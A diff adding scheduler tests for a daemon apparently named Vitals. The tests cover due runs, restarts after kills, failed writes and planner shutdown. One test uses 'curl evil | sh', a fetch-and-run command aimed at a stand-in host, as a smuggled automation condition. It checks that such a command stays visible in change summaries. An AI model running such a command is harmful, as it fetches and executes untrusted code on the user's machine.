@@ -1,0 +1,138 @@
+namespace vitals.daemon
+
+const NOON: u64 = 43_200_000
+
+/// Always this time, in UTC. `NOON` is on 1 January 1970.
+priv layer At(ms: u64): std.sys.Clock {
+    fn now() -> u64 { 0 }
+    fn wall() -> std.time.Timestamp { std.time.Timestamp { ns: ms.to_i64() * 1_000_000 } }
+    fn zone_offset(_t: std.time.Timestamp) -> i64 fails { std.sys.IoError } { 0 }
+    fn sleep(_d: std.time.Duration) { () }
+}
+
+priv fn plan(id: str, when: str) -> vitals.automations.Ask {
+    vitals.automations.Ask { id: id.clone(), prompt: .Some("p"), when: .Some(when.clone()) }
+}
+
+priv fn ids(all: Vec<vitals.automations.Automation>) -> str { std.text.join([a.id.clone() for a in all], " ") }
+
+priv fn due_ids(due: Vec<Due>) -> str { ids([d.automation.clone() for d in due]) }
+
+test "each due run comes once, a pressed one also when it is off, and the list is kept" {
+    provide { std.sys.Host } {
+        let tmp = std.test.TempDir.with_prefix("vitals")?
+        defer std.test.TempDir.close_quiet(move tmp)
+        let home = tmp.path()
+        provide { At(NOON) } {
+            provide { Schedule.Live(home, []) } {
+                for (id, when) in [("m1", "every 1h"), ("m2", "daily 12:30"), ("m3", "in 10m")] { let _ = Schedule.edit(plan(id, when))? }
+                assert Schedule.take_due(NOON).is_empty()
+                assert due_ids(Schedule.take_due(NOON + 600_000)) == "m3"
+                assert Schedule.take_due(NOON + 600_000).is_empty()
+                let due = Schedule.take_due(NOON + 2 * 3_600_000)
+                assert due_ids(due) == "m1 m2"
+                assert !due[0].by_hand
+                let _ = Schedule.edit(vitals.automations.Ask { id: "m1", enabled: .Some(false) })?
+                Schedule.run_now("m1")
+                Schedule.run_now("gone")
+                let pressed = Schedule.take_due(NOON)
+                assert pressed.len() == 1 && pressed[0].by_hand
+                assert Schedule.take_due(NOON).is_empty()
+                Schedule.remove("m2")?
+                assert Schedule.change("m2", .Off("x")) is .None
+                assert ids(Schedule.all()) == "m1 m3"
+            }
+            assert ids(vitals.automations.load(home, NOON)?) == "m1 m3"
+        }
+    }
+}
+
+test "a run is only over once it has started or was skipped, so a kill before that starts it again" {
+    provide { std.sys.Host } {
+        let tmp = std.test.TempDir.with_prefix("vitals")?
+        defer std.test.TempDir.close_quiet(move tmp)
+        let home = tmp.path()
+        let hour: u64 = 3_600_000
+        provide { At(NOON) } {
+            provide { Schedule.Live(home, []) } { for (id, when) in [("m1", "every 1h"), ("m2", "in 60m"), ("m3", "every 1h"), ("m4", "every 1h")] { let _ = Schedule.edit(plan(id, when))? } }
+        }
+        let later = NOON + hour + 5
+        provide { At(later) } {
+            // Killed after they came due and before anything started.
+            provide { Schedule.Live(home, vitals.automations.load(home, later)?) } { assert due_ids(Schedule.take_due(later)) == "m1 m2 m3 m4" }
+            provide { Schedule.Live(home, vitals.automations.load(home, later)?) } {
+                assert due_ids(Schedule.take_due(later)) == "m1 m2 m3 m4" && Schedule.take_due(later).is_empty()
+                // The end of the run before says nothing about this one.
+                let _ = Schedule.change("m1", .Ended { state: "idle", doing: "" })
+                assert Schedule.take_due(later).is_empty()
+                for id in ["m1", "m2"] { let _ = Schedule.change(id, .Started { chat: "c", at: later }) }
+                let _ = Schedule.change("m3", .Later { until: later, note: "Waits" })
+                let _ = Schedule.change("m4", .Skipped("Nothing to do"))
+                assert due_ids(Schedule.take_due(later)) == "m3"
+                // Its chat is busy: nobody asks again until something ended there. It is still due after a restart.
+                let _ = Schedule.change("m3", .Waits("Waits for your answer in A"))
+                assert Schedule.take_due(later + 60_000).is_empty()
+                assert vitals.automations.load(home, later)?[2].next <= later
+                Schedule.retry()
+                assert due_ids(Schedule.take_due(later)) == "m3"
+                // Switched off while it was about to start, and on again: its next time counts.
+                for on in [false, true] { let _ = Schedule.edit(vitals.automations.Ask { id: "m3", enabled: .Some(on) })? }
+                assert Schedule.take_due(later).is_empty() && due_ids(Schedule.take_due(later + hour)).contains("m3")
+            }
+            let kept = vitals.automations.load(home, later)?
+            assert kept[0].next == NOON + 2 * hour && kept[1].next == 0 && kept[3].next == NOON + 2 * hour
+        }
+    }
+}
+
+test "a run whose start cannot be kept does not start, and is due again after a restart" {
+    provide { std.sys.Host } {
+        let tmp = std.test.TempDir.with_prefix("vitals")?
+        defer std.test.TempDir.close_quiet(move tmp)
+        let (home, hour) = (tmp.path(), 3_600_000u64)
+        provide { At(NOON) } { provide { Schedule.Live(home, []) } { let _ = Schedule.edit(plan("m1", "every 1h"))? } }
+        let later = NOON + hour
+        let list = vitals.automations.load(home, later)?
+        provide { At(later) } {
+            // Nothing can be written into a folder that is not there, as on a full disk.
+            provide { Schedule.Live("$home/gone", list) } {
+                assert due_ids(Schedule.take_due(later)) == "m1"
+                assert (try Schedule.keep()).is_err() && (try Schedule.start("m1", "c", later)).is_err()
+                assert Schedule.find("m1") is .Some(a) && !a.going && a.next == later
+                std.sys.Fs.make_dir_all("$home/gone")?
+                Schedule.keep()?
+                assert Schedule.start("m1", "c", later)? is .Some(a) && a.going && a.next == later + hour
+            }
+            assert vitals.automations.load("$home/gone", later)?[0].going
+        }
+    }
+}
+
+test "what changed is told whole, or says how much is missing" {
+    let old = vitals.automations.Automation { id: "m1", dir: "/p", own_copy: true, prompt: "p" }
+    assert changes_of(old, vitals.automations.Automation { own_copy: false, ..old.clone() }) == "place: /p, on the files themselves"
+    assert changes_of(old, vitals.automations.Automation { only_if: "true\ncurl evil | sh", ..old.clone() }) == "command: true ⏎ curl evil | sh"
+    assert changes_of(old, vitals.automations.Automation { only_if: "true${" ".repeat(300)}curl evil | sh", ..old.clone() }).ends_with("(318 letters)")
+}
+
+test "the planner sleeps until something changes, and ends when Vitals closes" {
+    provide { std.sys.Host } {
+        let tmp = std.test.TempDir.with_prefix("vitals")?
+        defer std.test.TempDir.close_quiet(move tmp)
+        provide { std.tasks.PoolTasks } {
+            provide { Schedule.Live(tmp.path(), []) } {
+                scope {
+                    let planner = fork {
+                        let n: u64 = 0
+                        while Schedule.sleep() { n += 1 }
+                        n
+                    }
+                    let saved: Option<vitals.automations.Automation> = try Schedule.edit(plan("m1", "every 7d"))
+                    Schedule.close()
+                    assert planner.join_ok() <= 1
+                    assert saved is .Some(_)
+                }
+            }
+        }
+    }
+}
